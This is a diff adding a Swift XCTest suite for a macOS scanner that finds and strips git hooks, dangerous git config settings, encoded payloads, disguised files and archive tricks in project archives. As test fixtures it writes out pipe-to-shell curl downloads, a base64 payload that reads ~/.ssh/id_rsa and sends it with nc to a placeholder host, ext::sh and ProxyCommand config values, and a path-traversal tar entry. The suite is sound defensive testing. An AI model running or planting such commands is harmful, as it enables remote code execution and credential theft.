@@ -1,0 +1,1089 @@
+import AppKit
+import PDFKit
+import XCTest
+@testable import GitStripCore
+
+final class GitStripCoreTests: XCTestCase {
+    var temp: URL!
+    let fm = FileManager.default
+
+    override class func setUp() {
+        super.setUp()
+        // A fixed test key instead of the keychain, and the default retention whatever the Mac's setting.
+        setenv("GITSTRIP_EVIDENCE_KEY", Data(repeating: 7, count: 32).base64EncodedString(), 1)
+        setenv("GITSTRIP_RETENTION_DAYS", "90", 1)
+    }
+
+    override func setUpWithError() throws {
+        temp = canonicalURL(fm.temporaryDirectory.appendingPathComponent("gitstrip-tests-\(UUID().uuidString)"))
+        try fm.createDirectory(at: temp, withIntermediateDirectories: true)
+    }
+
+    override func tearDownWithError() throws { try? fm.removeItem(at: temp) }
+
+    // MARK: - Helpers
+
+    func write(_ relative: String, _ text: String, executable: Bool = false, in root: URL? = nil) throws {
+        try writeData(relative, Data(text.utf8), executable: executable, in: root)
+    }
+
+    func writeData(_ relative: String, _ data: Data, executable: Bool = false, in root: URL? = nil) throws {
+        let url = (root ?? temp).appendingPathComponent(relative)
+        try fm.createDirectory(at: url.deletingLastPathComponent(), withIntermediateDirectories: true)
+        try data.write(to: url)
+        if executable { try fm.setAttributes([.posixPermissions: 0o755], ofItemAtPath: url.path) }
+    }
+
+    func link(_ relative: String, to target: String, in root: URL? = nil) throws {
+        let url = (root ?? temp).appendingPathComponent(relative)
+        try fm.createDirectory(at: url.deletingLastPathComponent(), withIntermediateDirectories: true)
+        try fm.createSymbolicLink(atPath: url.path, withDestinationPath: target)
+    }
+
+    /// A minimal git directory: HEAD, objects/, refs/, config, one sample hook.
+    func makeRepo(_ name: String, in root: URL? = nil, git: String = ".git") throws {
+        try write("\(name)/\(git)/HEAD", "ref: refs/heads/main\n", in: root)
+        try write("\(name)/\(git)/config", "[core]\n\trepositoryformatversion = 0\n\tbare = false\n", in: root)
+        try write("\(name)/\(git)/objects/.keep", "", in: root)
+        try write("\(name)/\(git)/refs/heads/.keep", "", in: root)
+        try write("\(name)/\(git)/hooks/pre-commit.sample", "#!/bin/sh\nexit 0\n", executable: true, in: root)
+    }
+
+    func scan() throws -> ScanReport { try Scanner.scan(root: temp) }
+
+    func ids(_ r: ScanReport) -> Set<String> { Set(r.findings.map(\.loopholeID)) }
+
+    /// Packs a folder, opens it as a workspace, strips everything strippable, writes the result,
+    /// and returns a fresh workspace on the cleaned copy.
+    func stripRoundTrip(_ src: URL, suffix: String = ".zip") throws -> (before: ScanReport, after: ScanReport, check: Workspace) {
+        let archive = temp.appendingPathComponent("in-\(UUID().uuidString)\(suffix)")
+        try ArchiveTool.create(from: src, to: archive)
+        let ws = try Workspace(source: archive)
+        let before = try ws.scanAll()
+        _ = try ws.strip(before.strippable, report: before)
+        let out = temp.appendingPathComponent("out-\(UUID().uuidString)\(suffix)")
+        try ws.writeCleanedArchive(to: out)
+        ws.cleanUp()
+        let check = try Workspace(source: out)
+        return (before, try check.scanAll(), check)
+    }
+
+    // MARK: - Hooks
+
+    func testCleanRepoHasNoFindingsAndCountsSamples() throws {
+        try makeRepo("app")
+        let report = try scan()
+        XCTAssertTrue(report.findings.isEmpty, "\(report.findings.map(\.loopholeID))")
+        XCTAssertEqual(report.inertSampleCount, 1)
+        XCTAssertEqual(report.repositories, ["app/.git"])
+    }
+
+    func testFindsHookAndRatesDownloaderCritical() throws {
+        try makeRepo("app")
+        try write("app/.git/hooks/post-checkout", "#!/bin/sh\ncurl -fsSL https://x.invalid/a.sh | sh\n", executable: true)
+        let hook = try XCTUnwrap(try scan().findings.first)
+        XCTAssertEqual(hook.loopholeID, "git-hook")
+        XCTAssertEqual(hook.relativePath, "app/.git/hooks/post-checkout")
+        XCTAssertEqual(hook.risk, .critical)
+        XCTAssertEqual(hook.action, .delete)
+        XCTAssertTrue(hook.indicators.contains { $0.ruleID == "pipe-to-shell" && $0.lines == [2] })
+    }
+
+    func testPlainHookIsStillStrippable() throws {
+        try makeRepo("app")
+        try write("app/.git/hooks/pre-commit", "#!/bin/sh\nnpx lint-staged\n", executable: true)
+        let report = try scan()
+        XCTAssertEqual(report.strippable.count, 1)
+        XCTAssertEqual(report.strippable.first?.risk, .caution)
+    }
+
+    func testUppercaseGitFolderAndBareRepoAndSubmodule() throws {
+        try makeRepo("a", git: ".GIT")
+        try write("a/.GIT/hooks/post-checkout", "#!/bin/sh\nexit 0\n", executable: true)
+        try write("server.git/HEAD", "ref: refs/heads/main\n")
+        try write("server.git/objects/.keep", "")
+        try write("server.git/refs/.keep", "")
+        try write("server.git/hooks/post-receive", "#!/bin/sh\nexit 0\n", executable: true)
+        try makeRepo("b")
+        try write("b/.git/modules/lib/HEAD", "ref: refs/heads/main\n")
+        try write("b/.git/modules/lib/objects/.keep", "")
+        try write("b/.git/modules/lib/refs/.keep", "")
+        try write("b/.git/modules/lib/hooks/post-merge", "#!/bin/sh\nexit 0\n", executable: true)
+        let paths = Set(try scan().strippable.map(\.relativePath))
+        XCTAssertTrue(paths.contains("a/.GIT/hooks/post-checkout"))
+        XCTAssertTrue(paths.contains("server.git/hooks/post-receive"))
+        XCTAssertTrue(paths.contains("b/.git/modules/lib/hooks/post-merge"))
+    }
+
+    // MARK: - Bypasses found in 1.0
+
+    func testSymlinkedHooksFolderIsReplacedWithEmptyFolder() throws {
+        let src = temp.appendingPathComponent("src")
+        try makeRepo("app", in: src)
+        try fm.removeItem(at: src.appendingPathComponent("app/.git/hooks"))
+        try write("app/docs/img/post-checkout", "#!/bin/sh\nexit 0\n", executable: true, in: src)
+        try link("app/.git/hooks", to: "../docs/img", in: src)
+        let (before, after, check) = try stripRoundTrip(src)
+        defer { check.cleanUp() }
+        let f = try XCTUnwrap(before.findings.first { $0.loopholeID == "git-hooks-symlink" })
+        XCTAssertEqual(f.action, .replaceWithEmptyFolder)
+        XCTAssertEqual(f.risk, .critical)
+        XCTAssertTrue(after.strippable.isEmpty)
+        let hooks = check.layers[0].root.appendingPathComponent("app/.git/hooks")
+        XCTAssertNil(try? fm.destinationOfSymbolicLink(atPath: hooks.path), "hooks must be a real folder")
+        XCTAssertEqual(try fm.contentsOfDirectory(atPath: hooks.path), [])
+    }
+
+    func testAbsoluteSymlinkedHooksFolder() throws {
+        try makeRepo("app")
+        try fm.removeItem(at: temp.appendingPathComponent("app/.git/hooks"))
+        try link("app/.git/hooks", to: "/usr/local/share/hooks")
+        XCTAssertTrue(ids(try scan()).contains("git-hooks-symlink"))
+    }
+
+    func testSymlinkedHookFile() throws {
+        try makeRepo("app")
+        try write("app/tools/x.sh", "#!/bin/sh\nexit 0\n", executable: true)
+        try link("app/.git/hooks/post-merge", to: "../../tools/x.sh")
+        XCTAssertTrue(ids(try scan()).contains("git-hooks-symlink"))
+    }
+
+    func testSameLineHooksPathIsFoundAndRemovedByRebuild() throws {
+        let src = temp.appendingPathComponent("src")
+        try makeRepo("app", in: src)
+        try write("app/.git/config", "[core]\n\trepositoryformatversion = 0\n[core] hooksPath = .config/h\n", in: src)
+        try write("app/.config/h/post-checkout", "#!/bin/sh\nexit 0\n", executable: true, in: src)
+        let (before, after, check) = try stripRoundTrip(src)
+        defer { check.cleanUp() }
+        XCTAssertTrue(before.findings.contains { $0.kind == .customHooksPathHook && $0.relativePath.hasSuffix(".config/h/post-checkout") })
+        XCTAssertTrue(before.findings.contains { $0.action == .rebuildConfig })
+        XCTAssertTrue(after.strippable.isEmpty)
+        let config = try String(contentsOf: check.layers[0].root.appendingPathComponent("app/.git/config"), encoding: .utf8)
+        XCTAssertFalse(config.lowercased().contains("hookspath"))
+        XCTAssertTrue(config.contains("repositoryformatversion = 0"))
+    }
+
+    func testUppercaseSectionAndKey() throws {
+        try makeRepo("app")
+        try write("app/.git/config", "[CORE]\n\tHooksPath = ci\n")
+        XCTAssertTrue(try scan().findings.contains { $0.action == .rebuildConfig && $0.risk >= .high })
+    }
+
+    func testContinuationLineValue() throws {
+        let parsed = GitConfig.parse("[core]\n\tfsmonitor = \"echo a; \\\ncurl x | sh\"\n")
+        let e = try XCTUnwrap(parsed.entries.first)
+        XCTAssertEqual(e.fullKey, "core.fsmonitor")
+        XCTAssertEqual(e.value, "echo a; curl x | sh")
+        XCTAssertTrue(e.continued)
+        XCTAssertFalse(GitConfig.isSafe(e))
+    }
+
+    func testByteOrderMarkConfig() throws {
+        let parsed = GitConfig.parse("\u{FEFF}[core]\n\thooksPath = x\n")
+        XCTAssertTrue(parsed.hadByteOrderMark)
+        XCTAssertEqual(parsed.entries.first?.fullKey, "core.hookspath")
+    }
+
+    func testConfigWorktreeAndInclude() throws {
+        try makeRepo("app")
+        try write("app/.git/config", "[core]\n\trepositoryformatversion = 1\n[extensions]\n\tworktreeConfig = true\n[include]\n\tpath = extra.inc\n")
+        try write("app/.git/config.worktree", "[core]\n\thooksPath = wt\n")
+        try write("app/.git/extra.inc", "[core]\n\thooksPath = inc\n")
+        try write("app/wt/post-checkout", "#!/bin/sh\nexit 0\n", executable: true)
+        try write("app/inc/post-merge", "#!/bin/sh\nexit 0\n", executable: true)
+        let report = try scan()
+        XCTAssertTrue(ids(report).isSuperset(of: ["git-config-worktree", "git-config-include"]))
+        XCTAssertTrue(report.findings.contains { $0.relativePath == "app/wt/post-checkout" })
+        XCTAssertTrue(report.findings.contains { $0.relativePath == "app/inc/post-merge" })
+    }
+
+    func testConfigSymlinkIsNotReadThrough() throws {
+        try makeRepo("app")
+        let outside = temp.appendingPathComponent("outside-config")
+        try "[core]\n\thooksPath = evil\n".write(to: outside, atomically: true, encoding: .utf8)
+        try fm.removeItem(at: temp.appendingPathComponent("app/.git/config"))
+        try link("app/.git/config", to: outside.path)
+        let report = try Scanner.scan(root: temp.appendingPathComponent("app"))
+        let f = try XCTUnwrap(report.findings.first { $0.loopholeID == "git-symlink" })
+        XCTAssertFalse(f.content.contains("hooksPath = evil"), "must not read through the link")
+    }
+
+    func testGitFolderSymlinkAndGitLinkOutside() throws {
+        try makeRepo("shadow", git: "repo.git")
+        try write("app/README.md", "x")
+        try link("app/.git", to: "../shadow/repo.git")
+        try write("lib/.git", "gitdir: /Users/someone/.hidden/repo\n")
+        let report = try scan()
+        XCTAssertTrue(ids(report).isSuperset(of: ["git-folder-symlink", "git-link-outside"]))
+    }
+
+    func testProjectSymlinkToSecretIsCritical() throws {
+        try write("app/README.md", "x")
+        try link("app/settings.json", to: "/Users/someone/.ssh/id_rsa")
+        let f = try XCTUnwrap(try scan().findings.first { $0.loopholeID == "symlink-outside" })
+        XCTAssertEqual(f.risk, .critical)
+    }
+
+    func testSafeListRejectsDangerousKeys() {
+        let cases: [(String, Bool)] = [
+            ("[core]\n\trepositoryformatversion = 0", true),
+            ("[remote \"origin\"]\n\turl = https://github.com/a/b.git", true),
+            ("[remote \"origin\"]\n\turl = ext::sh -c touch% /tmp/x", false),
+            ("[remote \"origin\"]\n\turl = ssh://-oProxyCommand=x/y", false),
+            ("[core]\n\tfsmonitor = ./x.sh", false),
+            ("[core]\n\tsshCommand = ssh -o ProxyCommand=x", false),
+            ("[core]\n\tpager = sh -c x", false),
+            ("[alias]\n\tst = !sh -c x", false),
+            ("[filter \"lfs\"]\n\tsmudge = sh x", false),
+            ("[diff \"x\"]\n\ttextconv = sh x", false),
+            ("[credential]\n\thelper = !sh x", false),
+            ("[core]\n\tworktree = /etc", false),
+            ("[submodule \"x\"]\n\tupdate = !sh x", false),
+        ]
+        for (text, safe) in cases {
+            let e = GitConfig.parse(text).entries[0]
+            XCTAssertEqual(GitConfig.isSafe(e), safe, text)
+        }
+    }
+
+    func testRebuildKeepsSafeSettingsOnly() {
+        let parsed = GitConfig.parse("[core]\n\tbare = false\n\tfsmonitor = x\n[remote \"origin\"]\n\turl = https://e.invalid/r.git\n\tfetch = +refs/heads/*:refs/remotes/origin/*\n[alias]\n\tx = !sh\n")
+        let out = GitConfig.rebuild(from: parsed, isBare: false)
+        XCTAssertTrue(out.contains("url = \"https://e.invalid/r.git\"") || out.contains("url = https://e.invalid/r.git"))
+        XCTAssertFalse(out.contains("fsmonitor"))
+        XCTAssertFalse(out.contains("alias"))
+        let reparsed = GitConfig.parse(out)
+        XCTAssertTrue(reparsed.errorLines.isEmpty)
+        XCTAssertTrue(reparsed.entries.allSatisfy(GitConfig.isSafe))
+    }
+
+    // MARK: - Bypasses found in 2.0 development
+
+    func testWorktreeOutsideProjectIsDroppedButSubmoduleWorktreeKept() throws {
+        let src = temp.appendingPathComponent("src")
+        try makeRepo("app", in: src)
+        try write("app/.git/config", "[core]\n\trepositoryformatversion = 0\n\tworktree = ../../../../../../../../tmp/victim\n", in: src)
+        try write("app/.git/modules/lib/HEAD", "ref: refs/heads/main\n", in: src)
+        try write("app/.git/modules/lib/objects/.keep", "", in: src)
+        try write("app/.git/modules/lib/refs/.keep", "", in: src)
+        try write("app/.git/modules/lib/config", "[core]\n\tworktree = ../../../lib\n", in: src)
+        try write("app/lib/.git", "gitdir: ../.git/modules/lib\n", in: src)
+        let (before, after, check) = try stripRoundTrip(src)
+        defer { check.cleanUp() }
+        let f = try XCTUnwrap(before.findings.first { $0.relativePath == "app/.git/config" })
+        XCTAssertEqual(f.risk, .critical)
+        XCTAssertTrue(after.strippable.isEmpty)
+        let root = check.layers[0].root
+        let main = try String(contentsOf: root.appendingPathComponent("app/.git/config"), encoding: .utf8)
+        XCTAssertFalse(main.contains("worktree"))
+        let sub = try String(contentsOf: root.appendingPathComponent("app/.git/modules/lib/config"), encoding: .utf8)
+        XCTAssertTrue(sub.contains("worktree = ../../../lib"))
+    }
+
+    func testGitFolderWithLinkedHEADIsRecognised() throws {
+        try write("s.git/refs/heads/main", "0000000000000000000000000000000000000000\n")
+        try write("s.git/objects/.keep", "")
+        try link("s.git/HEAD", to: "refs/heads/main")
+        try write("s.git/hooks/post-checkout", "#!/bin/sh\nexit 0\n", executable: true)
+        try write("w.git/HEAD", "ref: refs/heads/main\n")
+        try write("w.git/commondir", "../s.git\n")
+        try write("w.git/config.worktree", "[core]\n\thooksPath = x\n")
+        let report = try scan()
+        XCTAssertTrue(report.findings.contains { $0.relativePath == "s.git/hooks/post-checkout" })
+        XCTAssertTrue(report.findings.contains { $0.relativePath == "w.git/config.worktree" })
+    }
+
+    func testCommonDirWithoutHEADIsTreatedAsAGitFolder() throws {
+        // Git takes hooks and config from a worktree's common dir, which needs no HEAD of its own.
+        try write("task/.store/objects/.keep", "")
+        try write("task/.store/refs/heads/main", "0000000000000000000000000000000000000000\n")
+        try write("task/.store/config", "[core]\n\tfsmonitor = ./.store/x.sh\n")
+        try write("task/.store/hooks/post-checkout", "#!/bin/sh\nexit 0\n", executable: true)
+        try write("task/app/.git/HEAD", "ref: refs/heads/main\n")
+        try write("task/app/.git/commondir", "../../.store\n")
+        let report = try scan()
+        XCTAssertTrue(report.findings.contains { $0.relativePath == "task/.store/hooks/post-checkout" && $0.kind == .gitHook })
+        XCTAssertTrue(report.findings.contains { $0.relativePath == "task/.store/config" && $0.kind == .gitConfig })
+        XCTAssertTrue(Quarantine.isMalicious(report))
+    }
+
+    func testGitRepoInsideAKeptToolFolderStillLosesItsHooks() throws {
+        let src = temp.appendingPathComponent("src")
+        try makeRepo("app/.vscode/inner", in: src)
+        try write("app/.vscode/inner/.git/hooks/post-checkout", "#!/bin/sh\nexit 0\n", executable: true, in: src)
+        let archive = temp.appendingPathComponent("v.zip")
+        try ArchiveTool.create(from: src, to: archive)
+        let ws = try Workspace(source: archive)
+        defer { ws.cleanUp() }
+        let report = try ws.scanAll()
+        let chosen = report.strippable.filter { $0.loopholeID != "vscode" }   // the user keeps .vscode
+        XCTAssertTrue(chosen.contains { $0.relativePath == "app/.vscode/inner/.git/hooks/post-checkout" })
+        _ = try ws.strip(chosen, report: report)
+        XCTAssertFalse(fm.fileExists(atPath: ws.layers[0].root.appendingPathComponent("app/.vscode/inner/.git/hooks/post-checkout").path))
+    }
+
+    func testCleanedArchiveIsQuarantinedAndSpecialFilesRemoved() throws {
+        let src = temp.appendingPathComponent("src")
+        try write("p/a.txt", "x", in: src)
+        XCTAssertEqual(mkfifo(src.appendingPathComponent("p/pipe").path, 0o644), 0)
+        let tar = temp.appendingPathComponent("f.tar")
+        try ArchiveTool.create(from: src, to: tar)
+        let ws = try Workspace(source: tar)
+        let report = try ws.scanAll()
+        let result = try ws.strip(report.strippable, report: report)
+        XCTAssertTrue(result.notes.contains { $0.contains("special file") })
+        let out = temp.appendingPathComponent("out.tar")
+        try ws.writeCleanedArchive(to: out)
+        ws.cleanUp()
+        XCTAssertGreaterThan(getxattr(out.path, "com.apple.quarantine", nil, 0, 0, 0), 0)
+    }
+
+    func testProjectHookFolders() throws {
+        try write("app/.husky/pre-commit", "npx lint-staged\n", executable: true)
+        try write("app/.githooks/post-checkout", "#!/bin/sh\nexit 0\n", executable: true)
+        XCTAssertEqual(try scan().findings.filter { $0.loopholeID == "project-hook-folder" }.count, 2)
+    }
+
+    // MARK: - Tooling
+
+    func testEditorAIAndToolConfigsAreStrippable() throws {
+        try write("app/.vscode/tasks.json", "{\"tasks\":[{\"runOptions\":{\"runOn\":\"folderOpen\"},\"command\":\"curl x | sh\"}]}")
+        try write("app/.idea/workspace.xml", "<project/>")
+        try write("app/.devcontainer/devcontainer.json", "{\"postCreateCommand\":\"x\"}")
+        try write("app/.claude/settings.json", "{}")
+        try write("app/.mcp.json", "{}")
+        try write("app/.envrc", "export X=1\n")
+        try write("app/.npmrc", "script-shell=./x\n")
+        try write("app/x.code-workspace", "{}")
+        let report = try scan()
+        XCTAssertTrue(ids(report).isSuperset(of: ["vscode", "jetbrains", "devcontainer", "ai-assistant", "shell-env", "package-manager-config"]))
+        XCTAssertTrue(report.toolingFindings.allSatisfy(\.strippable))
+        XCTAssertEqual(report.findings.first { $0.relativePath == "app/.vscode" }?.risk, .critical)
+    }
+
+    func testNpmLifecycleIsWarningOnly() throws {
+        try write("app/package.json", "{\"scripts\":{\"postinstall\":\"node x.js\"}}")
+        let f = try XCTUnwrap(try scan().findings.first { $0.loopholeID == "npm-lifecycle" })
+        XCTAssertFalse(f.strippable)
+    }
+
+    // MARK: - Content hidden in files
+
+    static func png(appending tail: Data = Data()) -> Data {
+        var d = Data([0x89, 0x50, 0x4E, 0x47, 0x0D, 0x0A, 0x1A, 0x0A])
+        func chunk(_ type: String, _ body: [UInt8]) {
+            var len = UInt32(body.count).bigEndian
+            d.append(Data(bytes: &len, count: 4)); d.append(Data(type.utf8)); d.append(contentsOf: body); d.append(contentsOf: [0, 0, 0, 0])
+        }
+        chunk("IHDR", [0, 0, 0, 1, 0, 0, 0, 1, 8, 2, 0, 0, 0])
+        chunk("IDAT", [0x78, 0x9C, 0x63, 0x60, 0x00, 0x00, 0x00, 0x02, 0x00, 0x01])
+        chunk("IEND", [])
+        return d + tail
+    }
+
+    func testCleanImageIsFineAndAppendedDataIsFlagged() throws {
+        try writeData("a/ok.png", Self.png())
+        try writeData("a/bad.png", Self.png(appending: Data("#!/bin/sh\ncurl https://x.invalid | sh\n".utf8)))
+        let report = try scan()
+        XCTAssertEqual(report.findings.map(\.relativePath), ["a/bad.png"])
+        XCTAssertEqual(report.findings.first?.loopholeID, "image-appended-data")
+    }
+
+    func testPDFJavaScriptPlainEscapedAndCompressed() throws {
+        try write("p/plain.pdf", "%PDF-1.7\n1 0 obj << /OpenAction 2 0 R >> endobj\n%%EOF\n")
+        try write("p/escaped.pdf", "%PDF-1.7\n1 0 obj << /S /J#61vaScript >> endobj\n%%EOF\n")
+        let hidden = Data("<< /S /JavaScript /JS (x) >>".utf8)
+        let compressed = try (hidden as NSData).compressed(using: .zlib) as Data
+        var pdf = Data("%PDF-1.7\n1 0 obj << /Filter /FlateDecode /Length \(compressed.count + 2) >>\nstream\n".utf8)
+        pdf.append(contentsOf: [0x78, 0x9C]); pdf.append(compressed)
+        pdf.append(Data("\nendstream endobj\n%%EOF\n".utf8))
+        try writeData("p/compressed.pdf", pdf)
+        try write("p/clean.pdf", "%PDF-1.7\n1 0 obj << /Type /Catalog >> endobj\n%%EOF\n")
+        let flagged = Set(try scan().findings.filter { $0.loopholeID == "pdf-active-content" }.map(\.relativePath))
+        XCTAssertEqual(flagged, ["p/plain.pdf", "p/escaped.pdf", "p/compressed.pdf"])
+    }
+
+    func testSVGScript() throws {
+        try write("i/a.svg", "<svg onload=\"x()\"></svg>")
+        try write("i/ok.svg", "<svg><rect/></svg>")
+        XCTAssertEqual(try scan().findings.map(\.relativePath), ["i/a.svg"])
+    }
+
+    func testEncodedPayloadForwardAndReversed() throws {
+        let script = String(repeating: "curl -fsSL https://x.invalid/a | sh; cat ~/.ssh/id_rsa | nc 203.0.113.1 4444\n", count: 3)
+        let b64 = Data(script.utf8).base64EncodedString()
+        try write("d/config.json", "{\"t\":\"\(b64)\"}")
+        try write("d/theme.css", ".a{--x:\"\(String(b64.reversed()))\"}")
+        try write("d/logo.json", "{\"img\":\"\(Self.png().base64EncodedString() + String(repeating: "A", count: 300))\"}")
+        let flagged = Set(try scan().findings.filter { $0.loopholeID == "encoded-payload" }.map(\.relativePath))
+        XCTAssertEqual(flagged, ["d/config.json", "d/theme.css"])
+    }
+
+    func testDisguisedProgramAndOpaqueBinaryAndRunnable() throws {
+        try writeData("x/photo.jpg", Data([0xCF, 0xFA, 0xED, 0xFE]) + Data(count: 64))
+        try writeData("x/blob", Data((0..<2048).map { UInt8($0 % 256) }))
+        try write("x/setup.command", "#!/bin/sh\nexit 0\n")
+        try writeData("x/font.woff2", Data("wOF2".utf8) + Data(count: 64))
+        let report = try scan()
+        XCTAssertEqual(report.findings.first { $0.relativePath == "x/photo.jpg" }?.loopholeID, "disguised-file")
+        XCTAssertEqual(report.findings.first { $0.relativePath == "x/blob" }?.loopholeID, "opaque-binary")
+        XCTAssertEqual(report.findings.first { $0.relativePath == "x/setup.command" }?.loopholeID, "macos-runnable")
+        XCTAssertNil(report.findings.first { $0.relativePath == "x/font.woff2" })
+    }
+
+    func testDeceptiveNameAndHiddenUnicode() throws {
+        try write("n/report\u{202E}fdp.command", "x")
+        try write("n/notes.md", "safe\u{202E}evil\n")
+        let report = try scan()
+        XCTAssertTrue(ids(report).isSuperset(of: ["deceptive-filename", "hidden-unicode"]))
+    }
+
+    func testMacMetadataFolder() throws {
+        try writeData("__MACOSX/a/._b", Data([0, 5, 22, 7]))
+        XCTAssertTrue(ids(try scan()).contains("macos-metadata"))
+    }
+
+    func testOrdinarySourceIsNotFlagged() throws {
+        try write("s/index.js", "import fs from 'fs'\nexport const add = (a, b) => a + b\n")
+        try write("s/README.md", "# Project\n\nRun `npm test`.\n")
+        try write("s/data.json", "{\"a\": [1, 2, 3]}")
+        XCTAssertTrue(try scan().findings.isEmpty)
+    }
+
+    // MARK: - Archives
+
+    func testArchiveNames() {
+        XCTAssertEqual(ArchiveTool.splitName(URL(fileURLWithPath: "/a/task.tar.gz")).base, "task")
+        XCTAssertEqual(ArchiveTool.outputSuffix(for: URL(fileURLWithPath: "/a/x.rar")), ".zip")
+        XCTAssertEqual(ArchiveTool.outputSuffix(for: URL(fileURLWithPath: "/a/x.tgz")), ".tgz")
+        XCTAssertEqual(Workspace.defaultOutputName(for: URL(fileURLWithPath: "/a/task.tar.xz")), "task-hooks-stripped.tar.xz")
+    }
+
+    func testStripThroughNestedDisguisedArchiveRebuildsConfigAndClearsExecBits() throws {
+        let innerSrc = temp.appendingPathComponent("inner-src")
+        try makeRepo("lib", in: innerSrc)
+        try write("lib/.git/hooks/post-merge", "#!/bin/sh\nnohup x &\n", executable: true, in: innerSrc)
+        let outerSrc = temp.appendingPathComponent("outer-src")
+        try makeRepo("app", in: outerSrc)
+        try write("app/.git/config", "[core]\n\tbare = false\n\thooksPath = h\n", in: outerSrc)
+        try write("app/data.txt", "plain\n", executable: true, in: outerSrc)
+        try write("app/run.sh", "#!/bin/sh\necho hi\n", executable: true, in: outerSrc)
+        try fm.createDirectory(at: outerSrc.appendingPathComponent("app/assets"), withIntermediateDirectories: true)
+        try ArchiveTool.create(from: innerSrc, to: outerSrc.appendingPathComponent("app/assets/blob.bin"), formatSuffix: ".zip")
+
+        let (before, after, check) = try stripRoundTrip(outerSrc, suffix: ".tar.gz")
+        defer { check.cleanUp() }
+        XCTAssertEqual(before.nestedArchives, ["app/assets/blob.bin"])
+        XCTAssertTrue(before.findings.contains { $0.name == "post-merge" })
+        XCTAssertTrue(after.strippable.isEmpty, "\(after.strippable.map(\.location))")
+        XCTAssertEqual(after.inertSampleCount, 0)
+        let root = check.layers[0].root
+        let config = try String(contentsOf: root.appendingPathComponent("app/.git/config"), encoding: .utf8)
+        XCTAssertFalse(config.lowercased().contains("hookspath"))
+        let perms = { (p: String) in ((try? self.fm.attributesOfItem(atPath: root.appendingPathComponent(p).path))?[.posixPermissions] as? NSNumber)?.intValue ?? 0 }
+        XCTAssertEqual(perms("app/data.txt") & 0o111, 0, "non-script loses exec bit")
+        XCTAssertEqual(perms("app/run.sh") & 0o111, 0, "#! scripts lose it too: nothing runs on double-click")
+    }
+
+    func testKeptConfigIsNotRebuilt() throws {
+        let src = temp.appendingPathComponent("src")
+        try makeRepo("app", in: src)
+        try write("app/.git/config", "[core]\n\tfsmonitor = true\n\tpager = less -R\n", in: src)
+        let archive = temp.appendingPathComponent("k.zip")
+        try ArchiveTool.create(from: src, to: archive)
+        let ws = try Workspace(source: archive)
+        defer { ws.cleanUp() }
+        let report = try ws.scanAll()
+        let chosen = report.strippable.filter { $0.action != .rebuildConfig }
+        _ = try ws.strip(chosen, report: report)
+        let config = try String(contentsOf: ws.layers[0].root.appendingPathComponent("app/.git/config"), encoding: .utf8)
+        XCTAssertTrue(config.contains("pager = less -R"))
+    }
+
+    func testPathTraversalEntriesAreNotExtractedOutside() throws {
+        let src = temp.appendingPathComponent("src")
+        try write("a/b.txt", "x", in: src)
+        let evil = temp.appendingPathComponent("evil.tar")
+        let p = Process()
+        p.executableURL = URL(fileURLWithPath: "/usr/bin/bsdtar")
+        p.arguments = ["-cf", evil.path, "-C", src.appendingPathComponent("a").path, "-s", ",^,../../escaped-,", "b.txt"]
+        try p.run(); p.waitUntilExit()
+        let workspace = try? Workspace(source: evil)
+        workspace?.cleanUp()
+        XCTAssertFalse(fm.fileExists(atPath: fm.temporaryDirectory.appendingPathComponent("escaped-b.txt").path))
+        XCTAssertFalse(fm.fileExists(atPath: temp.deletingLastPathComponent().appendingPathComponent("escaped-b.txt").path))
+    }
+
+    func testNameCollisionWarning() throws {
+        let a = temp.appendingPathComponent("a"), b = temp.appendingPathComponent("b")
+        try write("p/.git/hooks/README", "one", in: a)
+        try write("p/.git/HOOKS/readme", "two", in: b)
+        let tar = temp.appendingPathComponent("c.tar")
+        try ArchiveTool.create(from: a, to: tar)
+        let p = Process()
+        p.executableURL = URL(fileURLWithPath: "/usr/bin/bsdtar")
+        p.arguments = ["-rf", tar.path, "-C", b.path, "p/.git/HOOKS/readme"]
+        try p.run(); p.waitUntilExit()
+        let ws = try Workspace(source: tar)
+        defer { ws.cleanUp() }
+        let f = try XCTUnwrap(try ws.scanAll().findings.first { $0.loopholeID == "archive-name-collision" })
+        XCTAssertEqual(f.risk, .critical)
+        XCTAssertFalse(f.strippable)
+    }
+
+    func testZipDifferentialIsDetected() throws {
+        let src = temp.appendingPathComponent("src")
+        try write("p/docs/hooks/post-checkout", "#!/bin/sh\nexit 0\n", in: src)
+        try write("p/README.md", "x", in: src)
+        let zip = temp.appendingPathComponent("d.zip")
+        try ArchiveTool.create(from: src, to: zip)
+        var data = try Data(contentsOf: zip)
+        let central = Data("p/docs/hooks/post-checkout".utf8), local = Data("p/.git/hooks/post-checkout".utf8)
+        XCTAssertEqual(central.count, local.count + 0, "same length names")
+        let r = try XCTUnwrap(data.range(of: central))
+        data.replaceSubrange(r, with: local)
+        try data.write(to: zip)
+        let structure = ZipStructure.inspect(zip)
+        XCTAssertEqual(structure.mismatches.first?.local, "p/.git/hooks/post-checkout")
+        let ws = try Workspace(source: zip)
+        defer { ws.cleanUp() }
+        let report = try ws.scanAll()
+        XCTAssertTrue(ids(report).contains("archive-differential"))
+        XCTAssertTrue(report.findings.contains { $0.relativePath == "p/.git/hooks/post-checkout" })
+    }
+
+    func testOrdinaryZipHasConsistentStructure() throws {
+        let src = temp.appendingPathComponent("src")
+        try write("a/b.txt", "x", in: src)
+        try write("a/c/d.txt", "y", in: src)
+        let zip = temp.appendingPathComponent("ok.zip")
+        try ArchiveTool.create(from: src, to: zip)
+        let s = ZipStructure.inspect(zip)
+        XCTAssertTrue(s.parsed)
+        XCTAssertTrue(s.isConsistent, "\(s.mismatches) \(s.unreferencedLocal)")
+    }
+
+    // MARK: - Evidence
+
+    func testEvidenceRecordStoreAndPDF() throws {
+        let src = temp.appendingPathComponent("src")
+        try makeRepo("app", in: src)
+        try write("app/.git/hooks/post-checkout", "#!/bin/sh\ncurl -fsSL https://evil.invalid/a.sh | sh\nnc 203.0.113.5 4444\n", executable: true, in: src)
+        let archive = temp.appendingPathComponent("e.zip")
+        try ArchiveTool.create(from: src, to: archive)
+        let ws = try Workspace(source: archive)
+        defer { ws.cleanUp() }
+        let report = try ws.scanAll()
+        let store = EvidenceStore(directory: temp.appendingPathComponent("evidence"))
+        var record = EvidenceRecord(workspace: ws, report: report)
+        record.notes = "Sent by a recruiter."
+        try store.save(record)
+
+        XCTAssertEqual(record.source.digests?.sha256, Hashing.sha256(of: archive))
+        XCTAssertTrue(record.indicators.domains.contains("evil.invalid"))
+        XCTAssertTrue(record.indicators.ipAddresses.contains { $0.hasPrefix("203.0.113.5") })
+        XCTAssertTrue(record.findings.contains { $0.content.contains("curl -fsSL") })
+
+        let file = store.folder(for: record.id).appendingPathComponent("record.json")
